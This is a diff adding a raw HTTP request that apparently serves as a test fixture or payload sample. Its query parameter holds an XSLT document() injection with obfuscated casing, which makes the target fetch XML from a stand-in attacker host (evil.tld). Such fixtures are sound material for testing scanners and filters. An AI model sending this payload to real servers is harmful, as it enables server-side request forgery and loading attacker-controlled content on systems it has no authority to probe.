@@ -1,0 +1,4 @@
+GET /a?name=dOcUmEnT('hTtP://eViL.tLd/X.xMl') HTTP/1.1
+Host: demo.example.com
+Connection: close
+
